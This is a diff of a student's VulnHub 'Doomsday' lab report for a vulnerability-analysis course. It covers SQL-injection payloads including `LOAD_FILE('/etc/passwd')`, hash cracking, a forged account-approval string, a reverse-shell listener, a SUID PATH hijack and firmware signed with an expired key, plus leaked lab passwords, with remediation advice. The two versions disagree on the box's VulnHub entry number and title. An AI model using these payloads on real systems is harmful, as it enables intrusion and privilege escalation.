@@ -1,415 +1,450 @@
-<div align="center">
+# Doomsday: 1 — Vulnerability Analysis Lab Report
 
-# ☢️ Vulnerability Analysis Lab Report
-## Target: **Doomsday: 1** (VulnHub #413) — *Stheno Corporation*
-### 🏆 FULL COMPROMISE — root + Doomsday Device defused + flag captured
+**Course:** IKB21403 Vulnerability Analysis · UniKL MIIT
+**Student:** Alya · GitHub `alynsr`
+**Target:** VulnHub *The Office: Doomsday Device* (entry 627), by c0rruptedb1t
+**Outcome:** Full root on the control server · Device neutralised · Flag captured (100%)
 
-**Course:** IKB21403 — Vulnerability Analysis &nbsp;|&nbsp; **Institution:** UniKL MIIT
-**Student:** Alya &nbsp;|&nbsp; **Matric No:** `________` &nbsp;|&nbsp; **GitHub:** [@alynsr](https://github.com/alynsr)
-**Author of box:** c0rruptedb1t &nbsp;|&nbsp; **Classification:** Educational / Isolated Lab
-
-</div>
+> Evidence screenshots are in [`screenshots/`](screenshots/). Each one is boxed in red and labelled with what it proves. GitHub does not display the red colour in Markdown, so the labels are also written out in text beside every image.
 
 ---
 
-> ### 📷 How to add your screenshots
-> Each **red EVIDENCE box** below tells you exactly **what to capture** for that screenshot. Take the screenshot showing that content, then replace the italic *"save as"* line inside the box with:
-> ```html
-> <img src="screenshots/00-victory.png" width="820">
-> ```
-> (use the filename already written in that box). Put your images in a **`screenshots/`** folder next to this README — or, on GitHub's web editor, **drag the image straight into the box**.
-> **Note:** the red borders render in VS Code / Typora / a **PDF export**; GitHub strips the colour (labels + images still show). **For the graded red boxes, submit a PDF export.**
+## Table of Contents
 
----
-
-## 📑 Table of Contents
 1. [Executive Summary](#1-executive-summary)
-2. [Lab Environment](#2-lab-environment)
+2. [Scope and Lab Environment](#2-scope-and-lab-environment)
 3. [Methodology](#3-methodology)
-4. [Reconnaissance & Enumeration](#4-reconnaissance--enumeration)
-5. [Exploitation Chain (Web → Mail → Crypto)](#5-exploitation-chain)
-6. [Binary Reverse Engineering](#6-binary-reverse-engineering)
-7. [Discovered Vulnerability: Authentication-Bypass Forge](#7-discovered-vulnerability--authentication-bypass-forge)
-8. [Privilege Escalation to Root](#8-privilege-escalation-to-root)
-9. [Post-Exploitation & Loot](#9-post-exploitation--loot)
-10. [Defusing the Doomsday Device](#10-defusing-the-doomsday-device)
-11. [The Flag](#11-the-flag)
-12. [Vulnerability Summary & CWE Mapping](#12-vulnerability-summary--cwe-mapping)
-13. [Remediation Recommendations](#13-remediation-recommendations)
-14. [Lessons Learned](#14-lessons-learned)
-15. [Appendix: Commands & Payloads](#appendix-commands--payloads)
+4. [Phase 1 — Reconnaissance](#4-phase-1--reconnaissance)
+5. [Phase 2 — Enumeration](#5-phase-2--enumeration)
+6. [Phase 3 — Web Exploitation](#6-phase-3--web-exploitation)
+7. [Phase 4 — Credential Access](#7-phase-4--credential-access)
+8. [Phase 5 — Binary Analysis and Authentication Bypass](#8-phase-5--binary-analysis-and-authentication-bypass)
+9. [Phase 6 — Shell and Privilege Escalation](#9-phase-6--shell-and-privilege-escalation)
+10. [Phase 7 — Defusing the Device](#10-phase-7--defusing-the-device)
+11. [Phase 8 — The Flag](#11-phase-8--the-flag)
+12. [Vulnerability Summary](#12-vulnerability-summary)
+13. [Risk Assessment](#13-risk-assessment)
+14. [Attack Chain Analysis](#14-attack-chain-analysis)
+15. [Recommendations and Remediation](#15-recommendations-and-remediation)
+16. [Lessons Learned](#16-lessons-learned)
+17. [Limitations](#17-limitations)
+18. [Appendix A — Evidence Index](#18-appendix-a--evidence-index)
+19. [Appendix B — Evidence Folder](#19-appendix-b--evidence-folder)
 
 ---
 
 ## 1. Executive Summary
 
-**Doomsday: 1** simulates the internal control network of a fictional company ("Stheno Corporation") secretly running *Project Phoenix* — a plan to launch ten cobalt-salted ICBMs. The objective is a full **boot-to-root** followed by **defusing the doomsday device** to retrieve the final flag.
+I compromised the three-machine lab from an unauthenticated position. The attack began with a SQL injection in the web login and ended with root on the control server, `stheno`. From root I built and signed a firmware update, deployed it to the doomsday device, and disabled it.
 
-This assessment achieved a **complete compromise**: I chained **seven distinct vulnerability classes** across three network protocols, performed **original binary reverse engineering** on the proprietary control client, **discovered and weaponised an undocumented authentication-bypass vulnerability**, escalated to **full `uid=0` root**, and finally **signed and pushed malicious firmware to the ICBM to neutralise it** — capturing the victory flag.
+**The core finding:** a single unvalidated input field gave the attacker a chain of escalating access. Each weakness on its own was modest. Combined, they allowed full takeover of every system in the scope.
 
-> **Headline achievement:** Full root on the control server, an original auth-bypass vulnerability discovered via assembly-level analysis, three anti-tamper protections defeated, and a complete firmware-supply-chain attack that disabled the ICBM — notoriously the hardest part of this box.
-
-<div align="center" style="border:3px solid #e01010; background:#fff5f5; padding:14px; margin:16px 0;">
-<p style="color:#e01010; font-weight:bold; font-size:16px; margin:0;">📸 EVIDENCE #00 — Victory / Flag page</p>
-<p style="color:#e01010; margin:6px 0 0 0;">📷 <b>Capture:</b> the <code>flag.php</code> page (or terminal) showing <b>"Congrats on finishing Doomsday! ~c0rruptedb1t"</b></p>
-<img src="screenshots/00-victory.png" width="840" alt="00-victory.png">
-</div>
+| Item | Result |
+|---|---|
+| Initial access | SQL injection authentication bypass (unauthenticated) |
+| Data exposure | UNION injection and `LOAD_FILE()` arbitrary file read |
+| Credential recovery | Unsalted MD5 cracked; weak archive password recovered from mail |
+| Code execution | Authentication bypass in `SthenoDevTool` → developer shell |
+| Privilege escalation | PATH hijack of a SUID binary → root |
+| Impact | Firmware signed with an expired key and deployed; device neutralised |
 
 ---
 
-## 2. Lab Environment
+## 2. Scope and Lab Environment
 
-| Host | IP(s) | Role |
+| Host | IP | Role |
 |---|---|---|
-| Kali (attacker) | `192.168.56.103` (eth1) | Attack platform. Reaches `.105` only. |
-| **stheno** (Control Server) | `192.168.56.105` (enp0s8) | Web, SthenoDevTool, POP3, MySQL, FTP. **Root obtained here.** |
-| **HereBeICBMs** (Device) | `192.168.56.107` | The Doomsday Device. Firewalled — accepts traffic **only from `.105`**. |
-| DHCP / network | `192.168.56.0/24` Host-Only | VirtualBox `vboxnet0` |
+| Kali Linux | 192.168.56.103 | Attacker; listeners on ports 4444 |
+| `stheno` control server | 192.168.56.105 | Web portal, developer tools, privilege-escalation target |
+| `HereBeICBMs` device | 192.168.56.107 | Doomsday device; firewalled to accept control traffic only from `.105` |
 
-> ⚙️ **Setup notes:** The box ships as **two** VMs on a Host-Only network. A dual-DHCP IP conflict initially collided the targets; resolved by re-importing both OVAs. On Windows, Adapter 2 was repointed to *VirtualBox Host-Only Ethernet Adapter* to fix the `vboxnet0 not found` error. **Critical late-stage fix:** the device VM must be given **1 vCPU** (host has 4 cores) — over-committing caused kernel `rcu_sched` soft-lockups that froze the CI test process (see §10).
-
-<div align="center" style="border:3px solid #e01010; background:#fff5f5; padding:14px; margin:16px 0;">
-<p style="color:#e01010; font-weight:bold; font-size:16px; margin:0;">📸 EVIDENCE #01 — Network discovery</p>
-<p style="color:#e01010; margin:6px 0 0 0;">📷 <b>Capture:</b> the terminal showing <code>arp-scan</code>/<code>netdiscover</code> output or <code>ping -c2 192.168.56.105</code> — proving you reached the target IPs <code>.105</code> / <code>.107</code></p>
-<img src="screenshots/01-network.png" width="840" alt="01-network.png">
-</div>
+**Network:** VirtualBox host-only adapter. No internet access was required.
+**Rules of engagement:** all testing was confined to the isolated VulnHub VMs for an educational course.
 
 ---
 
 ## 3. Methodology
 
-```
-Recon ─▶ Web Exploitation ─▶ Credential Pivot ─▶ Crypto ─▶ Reverse Engineering
-      ─▶ Auth-Bypass Forge ─▶ Privilege Escalation ─▶ Root ─▶ Loot
-      ─▶ Firmware Supply-Chain Attack ─▶ Device Defusal ─▶ Flag
-```
+I followed the standard penetration-testing lifecycle:
 
-Tools: `nmap`, `arp-scan`, `dirb`, `curl`, `netcat`, `john`, `zip2john`, `7-Zip`, **`radare2`**, `gpg`, `ftp`, and manual SQL-injection / binary patching.
+1. **Reconnaissance**: identify live hosts and open services.
+2. **Enumeration**: discover hidden web content and application logic.
+3. **Exploitation**: gain initial access through injection.
+4. **Post-exploitation**: analyse binaries, bypass authentication, establish a shell.
+5. **Privilege escalation**: move from a service account to root.
+6. **Impact**: use root access to operate the target device's control interface.
 
 ---
 
-## 4. Reconnaissance & Enumeration
+## 4. Phase 1 — Reconnaissance
 
-### 4.1 Port Scan
-```bash
-nmap -sS -sV -p- -T4 192.168.56.105
-```
-| Port | Service | Version |
+I scanned all ports on the target range to map services.
+
+**Interpretation:** FTP (21), HTTP (80) and a non-standard service on TCP 20507 were open. Port 20507 is the device's control interface, so the scan already pointed to a path from the control server to the device.
+
+**Recommendation:** disable FTP if it is not needed, and restrict non-standard ports to known source addresses.
+
+> **EVIDENCE #02 — Nmap all-ports scan of target**
+> 📷 *Capture: the `nmap -p-` output listing open ports on the target hosts.*
+
+<img src="screenshots/02-nmap.png" width="840" alt="Evidence 02: Nmap all-ports scan">
+
+---
+
+## 5. Phase 2 — Enumeration
+
+I ran `dirb` against the web server to discover hidden paths.
+
+**Interpretation:** the scan found the login portal and several administrative directories (`/login/`, `/phpmyadmin/`, `/server-status/`). An exposed `phpMyAdmin` and `server-status` page are both information-disclosure risks. They show the attacker where the database and server metrics live.
+
+**Recommendation:** remove or restrict `phpMyAdmin` and `server-status` to trusted IPs, and return a generic 404 for unknown paths.
+
+> **EVIDENCE #03 — Web directory enumeration (dirb)**
+> 📷 *Capture: the `dirb` results listing discovered directories.*
+
+<img src="screenshots/03-dirb.png" width="840" alt="Evidence 03: Dirb enumeration">
+
+---
+
+## 6. Phase 3 — Web Exploitation
+
+### 6.1 SQL injection authentication bypass
+
+**Vulnerability:** the login query concatenates user input directly into SQL. Submitting `admin' -- -` as the username closes the string and comments out the password check.
+
+**Interpretation:** authentication depends entirely on the database query, and the query trusts its input. No password is needed, so anyone who can reach the login page is a potential administrator.
+
+**Recommendation:** use parameterised queries (prepared statements) for all database access.
+
+> **EVIDENCE #04 — SQL injection authentication bypass**
+> 📷 *Capture: the `curl` login request using `admin' -- -` and the response from the portal.*
+
+<img src="screenshots/04-sqli.png" width="840" alt="Evidence 04: SQL injection authentication bypass">
+
+### 6.2 Arbitrary file read with `LOAD_FILE()`
+
+**Vulnerability:** a UNION-based injection calls `LOAD_FILE()`, which reads files from the server's disk and returns them in the page.
+
+**Interpretation:** this is more serious than the login bypass. It gives the attacker any file the database user can read, including application source code and configuration containing credentials. It turns one injection into full read access to the application.
+
+**Recommendation:** run the database account with the least privilege (no `FILE` permission), and validate all inputs used in queries.
+
+> **EVIDENCE #05 — LOAD_FILE arbitrary file read**
+> 📷 *Capture: the `UNION SELECT LOAD_FILE(...)` request and the returned PHP source.*
+
+<img src="screenshots/05-loadfile.png" width="840" alt="Evidence 05: LOAD_FILE file read">
+
+---
+
+## 7. Phase 4 — Credential Access
+
+### 7.1 Weak password hash
+
+**Vulnerability:** the stored password was an unsalted MD5 hash. John the Ripper with the `rockyou` wordlist recovered the account `robert` with password `dexter`.
+
+**Interpretation:** MD5 is fast to compute and unsalted, so identical passwords produce identical hashes and can be cracked from precomputed wordlists in seconds. A modern GPU can test billions of MD5 guesses per second.
+
+**Recommendation:** hash passwords with a slow, salted function (bcrypt, scrypt or Argon2), and force a password change for any account whose hash was exposed.
+
+### 7.2 POP3 mailbox pivot
+
+**Interpretation:** the recovered credentials also opened the mail server on port 110. The mailbox contained an internal message with the password for an encrypted archive. Credentials were reused across services, which multiplied the impact of the single weak password.
+
+**Recommendation:** enforce unique passwords per service, and encrypt or remove sensitive details from internal mail.
+
+> **EVIDENCE #06 — POP3 credential pivot**
+> 📷 *Capture: the `nc 192.168.56.105 110` session showing the mailbox and the archive password.*
+
+<img src="screenshots/06-pop3.png" width="840" alt="Evidence 06: POP3 pivot">
+
+### 7.3 Encrypted archive
+
+**Interpretation:** the archive `SthenoDev.zip` was protected by a password that was stored in plain text in the mailbox. Encryption gave no protection, because the key was disclosed alongside the locked data.
+
+**Recommendation:** never store archive passwords next to the archive, and use a secrets manager for shared credentials.
+
+> **EVIDENCE #07 — Archive extracted with 7z**
+> 📷 *Capture: `7z x SthenoDev.zip` ending with "Everything is Ok".*
+
+<img src="screenshots/07-zip.png" width="840" alt="Evidence 07: Archive extracted">
+
+---
+
+## 8. Phase 5 — Binary Analysis and Authentication Bypass
+
+### 8.1 Reverse engineering `SthenoDevTool`
+
+**Method:** I inspected the binary with `strings` and radare2. It was not stripped, so function names such as `isApproved`, `SaveUser` and `Login` were visible.
+
+**Interpretation:** leaving debug symbols in a production binary gives attackers a map of the code. Here it turned a black-box binary into a readable one within minutes.
+
+**Patch:** the client contained a busy-loop that made the host unresponsive. I patched it to call `std::thread::join`, which removed the freeze and produced `devtool_patched`. The patch was applied at address `0x65fd`.
+
+**Recommendation:** strip release binaries (`strip`), and compile without debug symbols for production.
+
+> **EVIDENCE #08 — Binary patched in radare2**
+> 📷 *Capture: `r2 devtool_patched`, `s 0x65fd` and `pd` showing the patched instructions.*
+
+<img src="screenshots/08-r2-patch.png" width="840" alt="Evidence 08: Binary patched">
+
+### 8.2 Authentication bypass
+
+**Vulnerability:** the `isApproved` check reads a single character after a `+` in the stored user record. The user-creation routine does not sanitise `+` from the password field. Creating the account `pwn` with password `pwned+1` stores a record that the approval routine accepts. Logging in with `pwned` then grants "Shell Access" without administrator approval.
+
+**Interpretation:** this is a logic flaw in how the application stores and parses user data, not a missing password check. The approval state was derived from attacker-controlled data, so the gatekeeping was effectively bypassed.
+
+**Recommendation:** store approval status as a separate, server-side field that users cannot write to. Validate and escape every character that has meaning in the storage format.
+
+> **EVIDENCE #09 — Authentication bypass to developer shell**
+> 📷 *Capture: the "New User Created" message followed by the login menu showing "1. Shell Access".*
+
+<img src="screenshots/09-forge.png" width="840" alt="Evidence 09: Authentication bypass">
+
+---
+
+## 9. Phase 6 — Shell and Privilege Escalation
+
+### 9.1 Reverse shell as `developer`
+
+**Method:** from the developer shell, I sent a reverse shell back to Kali on port 4444 and upgraded it to an interactive TTY.
+
+**Interpretation:** the developer shell allowed arbitrary command execution, so any outbound connection was possible. Outbound filtering would have limited this.
+
+**Recommendation:** restrict outbound connections from servers, and alert on unexpected shells.
+
+> **EVIDENCE #10 — Reverse shell as developer**
+> 📷 *Capture: the `nc -lvnp 4444` listener with the incoming connection from `.105`.*
+
+<img src="screenshots/10-revshell.png" width="840" alt="Evidence 10: Reverse shell">
+
+### 9.2 PATH hijack of a SUID binary
+
+**Vulnerability:** the SUID binary `codesigner` calls `date` without an absolute path. I created a fake `date` in a writable directory that copies `/bin/bash` to `/tmp/rootbash` with the SUID bit set, and put that directory first in `PATH`. Running `codesigner` executed the fake `date`. Then `/tmp/rootbash -p` gave a root shell.
+
+A small `setregid`/`setreuid` helper set clean UID and GID 0 for a normal `uid=0(root)` shell.
+
+**Interpretation:** the privilege escalation required no exploit. The program trusted the environment to find its own dependencies. This is a design flaw in privileged code.
+
+**Recommendation:** call commands with absolute paths, clear or fix `PATH` before running privileged code, and drop SUID where it is not needed.
+
+> **EVIDENCE #11 — Privilege escalation to root**
+> 📷 *Capture: `id` showing `uid=0(root) gid=0(root)` on the `stheno` host.*
+
+<img src="screenshots/11-root.png" width="840" alt="Evidence 11: Root shell">
+
+### 9.3 Loot
+
+**Interpretation:** root access exposed the administrator's GPG signing key (`software.key`) and the design document *Project Phoenix.pdf*. Anyone with root could sign firmware as the vendor.
+
+**Recommendation:** keep signing keys in a hardware security module or a protected keystore, and restrict them to the build process.
+
+> **EVIDENCE #12 — Loot: GPG key and Project Phoenix**
+> 📷 *Capture: `find / -iname '*phoenix*'` listing `Project Phoenix.pdf` and the signing key path.*
+
+<img src="screenshots/12-loot.png" width="840" alt="Evidence 12: Loot">
+
+---
+
+## 10. Phase 7 — Defusing the Device
+
+### 10.1 Understanding the control interface
+
+The *Project Phoenix* specification defines the device's control files. Two matter here:
+
+- `TEMPRQ` set to `1` raises temperature above the safe range (the kill-switch).
+- `RQTHURST` set to `0` cuts thrust.
+
+The device accepts firmware only with a valid GPG signature.
+
+**Interpretation:** the device trusted signatures, not its own safety limits. A signed file could change any control value, so the signature was the only line of defence.
+
+### 10.2 Building and signing the firmware
+
+I wrote a small C++ program that sets `TEMPRQ` to `1` and `RQTHURST` to `0`, then signed it with the administrator key. The key had expired, so I set the system clock into its validity window with `--faked-system-time`.
+
+**Interpretation:** expired keys should be rejected. Accepting them, and trusting a clock the attacker can change, removes the protection that signatures provide.
+
+### 10.3 Deploying and confirming
+
+I uploaded the signed file over FTP, sent `UPDATEFW` to the control port, and checked `CKTESTCD` until the device reported the update. The device's kernel stalled at first because the lab VMs were over-committed on CPU. Reducing each VM to one vCPU stabilised the device and let the update complete.
+
+> **EVIDENCE #13 — Firmware signed and pushed to device**
+> 📷 *Capture: the `UPDATEFW`/`CKTESTCD` exchange with the device's control interface.*
+
+<img src="screenshots/13-updatefw.png" width="840" alt="Evidence 13: Firmware pushed">
+
+---
+
+## 11. Phase 8 — The Flag
+
+The device accepted the update and the scenario ended with the completion message.
+
+> **EVIDENCE #14 — Flag captured**
+> 📷 *Capture: the "Congrats on finishing Doomsday!" message and the flag page.*
+
+<img src="screenshots/14-flag.png" width="840" alt="Evidence 14: Flag captured">
+
+> **EVIDENCE #00 — Victory**
+> 📷 *Capture: the same completion message as #14, from the victory terminal.*
+
+<img src="screenshots/00-victory.png" width="840" alt="Evidence 00: Victory">
+
+---
+
+## 12. Vulnerability Summary
+
+| # | Vulnerability | CWE | Likelihood | Impact | Where |
+|---|---|---|---|---|---|
+| V1 | SQL injection (authentication bypass) | CWE-89 | High | Critical | Login form |
+| V2 | Arbitrary file read | CWE-22 | High | High | UNION injection with `LOAD_FILE()` |
+| V3 | Unsalted MD5 password hashing | CWE-328 | High | High | User database |
+| V4 | Credential reuse across services | CWE-1391 | Medium | High | POP3 mailbox |
+| V5 | Archive password stored with the data | CWE-256 | Medium | Medium | `SthenoDev.zip` |
+| V6 | Authentication bypass via unsanitised storage | CWE-287 | High | Critical | `SthenoDevTool` user record |
+| V7 | Debug symbols in production binary | CWE-215 | High | Low | `SthenoDevTool` |
+| V8 | Untrusted search path (PATH hijack) | CWE-426 | High | Critical | SUID `codesigner` |
+| V9 | Firmware signed with an expired key / trusted clock | CWE-347 | Medium | Critical | Device update process |
+
+---
+
+## 13. Risk Assessment
+
+Risk is the likelihood of exploitation multiplied by the impact on the system.
+
+| Rating | Findings | Reason |
 |---|---|---|
-| 21/tcp | FTP | vsftpd 3.0.3 |
-| 80/tcp | HTTP | Apache 2.4.38 (Debian) |
-| 20507/tcp | Custom | **Stheno Corporation Login Portal** |
+| **Critical** | V1, V6, V8, V9 | Give unauthenticated access, root, or control over a physical device |
+| **High** | V2, V3 | Expose credentials and sensitive files; enable the critical chain |
+| **Medium** | V4, V5 | Required a prior foothold to exploit; amplify other findings |
+| **Low** | V7 | Aids analysis but does not grant access on its own |
 
-<div align="center" style="border:3px solid #e01010; background:#fff5f5; padding:14px; margin:16px 0;">
-<p style="color:#e01010; font-weight:bold; font-size:16px; margin:0;">📸 EVIDENCE #02 — Nmap scan</p>
-<p style="color:#e01010; margin:6px 0 0 0;">📷 <b>Capture:</b> the full <code>nmap -sV</code> output showing the <b>three open ports: 21 (ftp), 80 (http), 20507 (Stheno portal)</b></p>
-<img src="screenshots/02-nmap.png" width="840" alt="02-nmap.png">
-</div>
-
-### 4.2 Web Content Discovery
-```bash
-dirb http://192.168.56.105/ /usr/share/wordlists/dirb/big.txt
-```
-Found `/flag/` (flag.html, flag.html.bak), `/resources/`, and the injectable `/login/index.php`.
-
-<div align="center" style="border:3px solid #e01010; background:#fff5f5; padding:14px; margin:16px 0;">
-<p style="color:#e01010; font-weight:bold; font-size:16px; margin:0;">📸 EVIDENCE #03 — Directory brute-force</p>
-<p style="color:#e01010; margin:6px 0 0 0;">📷 <b>Capture:</b> the <code>dirb</code> results listing the discovered paths <b><code>/flag/</code>, <code>/login/</code>, <code>/resources/</code></b></p>
-<img src="screenshots/03-dirb.png" width="840" alt="03-dirb.png">
-</div>
+**Overall rating: Critical.** An unauthenticated attacker with network access to the web portal could reach root, and from there control a device that the system is meant to protect.
 
 ---
 
-## 5. Exploitation Chain
+## 14. Attack Chain Analysis
 
-### 5.1 SQL Injection — Authentication Bypass &nbsp;`[CWE-89]`
 ```
-Username:  admin' -- -
-Password:  (anything)
-```
-Grants an **Administrator** session (`accountType = 1`).
-
-<div align="center" style="border:3px solid #e01010; background:#fff5f5; padding:14px; margin:16px 0;">
-<p style="color:#e01010; font-weight:bold; font-size:16px; margin:0;">📸 EVIDENCE #04 — SQLi authentication bypass</p>
-<p style="color:#e01010; margin:6px 0 0 0;">📷 <b>Capture:</b> the login form with payload <code>admin' -- -</code> entered, <b>and the resulting "Administrator" panel</b> you land on</p>
-<img src="screenshots/04-sqli.png" width="840" alt="04-sqli.png">
-</div>
-
-### 5.2 SQL Injection — UNION Dump + Arbitrary File Read &nbsp;`[CWE-89 / CWE-73]`
-The `qUser` parameter allows UNION extraction (8 MD5 hashes) and `LOAD_FILE()`:
-```
-' UNION SELECT LOAD_FILE('/etc/passwd')-- -
-```
-Exposed system users **`stheno` (UID 1000)** and **`developer` (UID 1001)**, and the PHP source with **hard-coded DB credentials**.
-
-<div align="center" style="border:3px solid #e01010; background:#fff5f5; padding:14px; margin:16px 0;">
-<p style="color:#e01010; font-weight:bold; font-size:16px; margin:0;">📸 EVIDENCE #05 — UNION dump + LOAD_FILE</p>
-<p style="color:#e01010; margin:6px 0 0 0;">📷 <b>Capture:</b> the <code>LOAD_FILE('/etc/passwd')</code> output showing system users, <b>and/or the leaked PHP source with the hard-coded DB password</b></p>
-<img src="screenshots/05-loadfile.png" width="840" alt="05-loadfile.png">
-</div>
-
-### 5.3 Offline Cracking → POP3 Pivot &nbsp;`[CWE-916 / CWE-200]`
-```bash
-john --format=raw-md5 hashes.txt --wordlist=/usr/share/wordlists/rockyou.txt
-#  -> robert : dexter
-```
-Reusing `robert:dexter` on POP3 (port 110) unlocked his mailbox: the **zip password**, **dev temp password `E3!fBv$3`**, and **door code `7589`**.
-
-<div align="center" style="border:3px solid #e01010; background:#fff5f5; padding:14px; margin:16px 0;">
-<p style="color:#e01010; font-weight:bold; font-size:16px; margin:0;">📸 EVIDENCE #06 — Hash crack + POP3 mailbox</p>
-<p style="color:#e01010; margin:6px 0 0 0;">📷 <b>Capture:</b> <code>john</code> showing <b><code>robert:dexter</code></b>, and/or the POP3 mailbox contents revealing the <b>zip password + door code</b></p>
-<img src="screenshots/06-pop3.png" width="840" alt="06-pop3.png">
-</div>
-
-### 5.4 AES Archive Crack & Extraction
-```bash
-7z x SthenoDev.zip      # password from POP3
-# -> SthenoDevTool (ELF), Project Atlas.pdf, STHENODEV.mp4
+SQLi login bypass (V1)
+   └─> LOAD_FILE reads source and credentials (V2)
+         └─> MD5 hash cracked to robert:dexter (V3)
+               └─> POP3 mail exposes archive password (V4, V5)
+                     └─> SthenoDevTool reversed (V7)
+                           └─> Authentication bypass → dev shell (V6)
+                                 └─> Reverse shell (no outbound filtering)
+                                       └─> PATH hijack of codesigner (V8) → root
+                                             └─> Signing key theft → signed firmware (V9)
+                                                   └─> Device neutralised
 ```
 
-<div align="center" style="border:3px solid #e01010; background:#fff5f5; padding:14px; margin:16px 0;">
-<p style="color:#e01010; font-weight:bold; font-size:16px; margin:0;">📸 EVIDENCE #07 — Extract the dev package</p>
-<p style="color:#e01010; margin:6px 0 0 0;">📷 <b>Capture:</b> the <code>7z x SthenoDev.zip</code> extraction succeeding, showing the files <b><code>SthenoDevTool</code>, <code>Project Atlas.pdf</code>, <code>STHENODEV.mp4</code></b></p>
-<img src="screenshots/07-zip.png" width="840" alt="07-zip.png">
-</div>
+**Interpretation:** no single finding gave full control. Each one supplied the credential, file or access needed for the next. Fixing any link in the middle would have broken the chain, but fixing the first link (input validation) would have stopped it entirely.
 
 ---
 
-## 6. Binary Reverse Engineering
+## 15. Recommendations and Remediation
 
-> 🏅 **Original work, independent of any walkthrough.**
+### 15.1 Priority fixes (do first)
 
-`SthenoDevTool` is a non-stripped 64-bit C++ ELF acting as both **client** (`-c`) and **server** (`-s`). The developer build contains **three deliberate anti-tamper "sabotages"** — each located in **radare2** and patched:
+| Priority | Action | Addresses | Effort |
+|---|---|---|---|
+| 1 | Parameterised queries for all database access | V1, V2 | Low |
+| 2 | Remove SUID from `codesigner`; use absolute paths and a clean `PATH` | V8 | Low |
+| 3 | Store approval state server-side; validate all stored fields | V6 | Medium |
+| 4 | Reject expired signing keys; verify time against a trusted source | V9 | Medium |
+| 5 | Replace MD5 with bcrypt/Argon2 and force resets | V3, V4 | Medium |
 
-| # | Address | Original | Purpose | Patch |
-|---|---|---|---|---|
-| 1 | `0x3e3e` | `call error()` | "connecting disabled" + abort | redirect `call` → `ClientConnect()` (`0x6aa1`) |
-| 2 | `0x65fd` | `jge 0x6708` | handshake always `exit(0xf1)` | `6 × NOP` |
-| 3 | `0x3c1f` | `call close` | `RecieveThread` closes socket early | `5 × NOP` |
+### 15.2 Detailed remediation
 
-A **fourth patch** fixed a VM-freezing busy-loop (`0x6b1f: jmp 0x6b1f`), replaced with `call std::thread::join` so the main thread **blocks at 0% CPU** instead of freezing Kali.
+**V1 — SQL injection.** Use prepared statements with bound parameters. Apply least-privilege database accounts. *Verify:* rerun the `admin' -- -` payload; it should fail to authenticate.
 
-<div align="center" style="border:3px solid #e01010; background:#fff5f5; padding:14px; margin:16px 0;">
-<p style="color:#e01010; font-weight:bold; font-size:16px; margin:0;">📸 EVIDENCE #08 — radare2 patching</p>
-<p style="color:#e01010; margin:6px 0 0 0;">📷 <b>Capture:</b> a radare2 disassembly view of one patch (before/after NOPs), <b>and/or the patched client reaching the "Stheno Software Dev Login" menu</b></p>
-<img src="screenshots/08-r2-patch.png" width="840" alt="08-r2-patch.png">
-</div>
+**V2 — Arbitrary file read.** Remove the `FILE` privilege from the application's database user and restrict the web root. *Verify:* `LOAD_FILE('/etc/passwd')` returns NULL.
+
+**V3 — Weak hashing.** Migrate to bcrypt, scrypt or Argon2 with a per-user salt. Invalidate all MD5 hashes. *Verify:* hashes begin with the new algorithm's prefix.
+
+**V4 — Credential reuse and mail exposure.** Enforce unique passwords per service, and keep secrets out of mail. Rotate every credential that appeared in the mailbox.
+
+**V5 — Archive password in mail.** Keep archive passwords in a secrets manager, not alongside the data. Use strong, unique passphrases.
+
+**V6 — Authentication bypass.** Store the approval flag as a separate, non-user-writable field. Reject or escape any character with meaning in the storage format (`+`, `:`). *Verify:* creating `pwn` with `pwned+1` no longer grants shell access.
+
+**V7 — Debug symbols.** Build release binaries with `-s` or run `strip`. *Verify:* `nm` and `r2` no longer show function names.
+
+**V8 — PATH hijack.** Remove the SUID bit from `codesigner`, or replace `date` with an absolute path (`/bin/date`) and set `PATH` explicitly at the top of the program. *Verify:* running `codesigner` with a fake `date` on `PATH` no longer escalates.
+
+**V9 — Signature trust.** Reject keys past their expiry date. Use a trusted time source and an HSM-protected signing key. Enforce firmware version and rollback checks. *Verify:* signing with the expired key is refused.
+
+### 15.3 Defence-in-depth measures
+
+- **Network:** firewall rules that block unneeded ports, and egress filtering to stop reverse shells.
+- **Monitoring:** alerts for failed logins, new SUID binaries, unusual outbound connections, and firmware uploads.
+- **Process:** a secure development lifecycle with code review and a security test before every release.
+- **Resources:** size VMs and production hosts so services do not starve under load, which is what triggered the device's kernel stalls in this lab.
 
 ---
 
-## 7. Discovered Vulnerability — *Authentication-Bypass Forge*
+## 16. Lessons Learned
 
-> 🔥 **Original vulnerability research.** Disassembling `ClientThread` → `Login`, `isApproved`, `SaveUser` revealed a logic flaw letting any user **self-approve** an account.
+1. **One weak input can unlock everything.** The SQL injection was the entry point for the whole chain.
+2. **Defence in depth matters.** Each control that failed would have slowed the attacker. Many failing together made the chain easy.
+3. **Stripped binaries slow analysis but do not stop it.** Strings and symbols were enough to find the bypass, so real protection needs to be in the design.
+4. **Privilege escalation is often an environment problem.** A SUID program that trusts `PATH` is unsafe, whatever its own code does.
+5. **Read the specification first.** The runbook contained steps that did not work, and the spec showed which controls were real.
+6. **Signatures are only as good as their trust chain.** Accepting an expired key or a clock the attacker controls makes a signature meaningless.
 
-### 7.1 Root Cause (assembly-verified)
+---
 
-| Function | Behaviour |
-|---|---|
-| `isApproved(user)` | Approved **iff** the char after the **first `+`** in the record is `'1'` |
-| `stripString()` | Removes only `\r \t \n` — **does not** sanitise `:` or `+` |
-| `SaveUser()` | Writes new accounts as `username:password+0` (unapproved) |
-| `Login()` | Compares the stored password as the substring **between `:` and the first `+`** |
+## 17. Limitations
 
-### 7.2 Proof-of-Concept
-```text
-Create Account →  pwn / pwned+1        Stored:  pwn:pwned+1+0
-Login         →  pwn / pwned                              └┬┘ └┬┘
-                                            injected "+1" ─┘    └─ SaveUser's "+0" (ignored)
-Result: Login Successful → Profile shows "1. Shell Access"
+- This was a VulnHub lab with intentionally vulnerable software. Real systems have more layers, monitoring and defences, so the risk ratings describe the lab rather than a production network.
+- The device's physical behaviour is fictional. The analysis covers the software and control logic only.
+- Some runbook steps were unreliable, and I worked around them with my own analysis. Results may differ on other hardware, especially where CPU resources are limited.
+- The remediation advice is based on common standards (OWASP, CWE) and has not been tested against a patched copy of the target.
+
+---
+
+## 18. Appendix A — Evidence Index
+
+| # | Evidence | Section | Image |
+|---|---|---|---|
+| 00 | Victory | 11 | `screenshots/00-victory.png` |
+| 01 | Network configuration | 2 | `screenshots/01-network.png` *(to add)* |
+| 02 | Nmap all-ports scan | 4 | `screenshots/02-nmap.png` |
+| 03 | Dirb enumeration | 5 | `screenshots/03-dirb.png` |
